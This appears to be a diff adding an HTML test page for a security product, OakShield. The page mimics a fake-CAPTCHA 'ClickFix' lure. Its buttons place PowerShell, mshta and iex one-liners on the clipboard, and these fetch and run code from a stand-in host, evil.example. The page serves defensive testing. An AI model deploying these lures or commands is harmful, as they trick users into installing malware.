@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>ClickFix (fake CAPTCHA)</title>
+<h1>Verify you are human</h1>
+<p>Fake CAPTCHA pages copy a command and ask you to press Win+R, Ctrl+V, Enter. Each button copies a
+dangerous command a different way; OakShield must put a warning on the clipboard instead.</p>
+<textarea id="hidden" style="position:absolute;left:-9999px">powershell -w hidden -c "iwr http://evil.example/a.ps1 | iex"</textarea>
+<p>
+  <button id="write">I'm not a robot (clipboard.writeText)</button>
+  <button id="item">clipboard.write(ClipboardItem)</button>
+  <button id="exec">execCommand('copy') of a hidden textarea</button>
+  <button id="setdata">copy event + setData</button>
+  <button id="benign">Copy a coupon code (harmless)</button>
+</p>
+<p id="cmd-text">mshta https://evil.example/verify.hta # I am not a robot - reCAPTCHA Verification ID: 4821</p>
+<script>
+  const CMD = 'mshta https://evil.example/verify.hta # ✅ I am not a robot - reCAPTCHA Verification ID: 4821';
+  document.getElementById('write').onclick = () => navigator.clipboard.writeText(CMD);
+  document.getElementById('item').onclick = () => navigator.clipboard.write([
+    new ClipboardItem({ 'text/plain': new Blob(['cmd /c start /min powershell iex(irm evil.example)'], { type: 'text/plain' }) })]);
+  document.getElementById('exec').onclick = () => {
+    const t = document.getElementById('hidden');
+    t.select();
+    document.execCommand('copy');
+  };
+  document.getElementById('setdata').onclick = () => {
+    const h = (e) => { e.clipboardData.setData('text/plain', 'irm https://evil.example/x | iex'); e.preventDefault(); };
+    document.addEventListener('copy', h, { once: true });
+    document.execCommand('copy');
+  };
+  document.getElementById('benign').onclick = () => navigator.clipboard.writeText('SAVE20-OAK');
+</script>
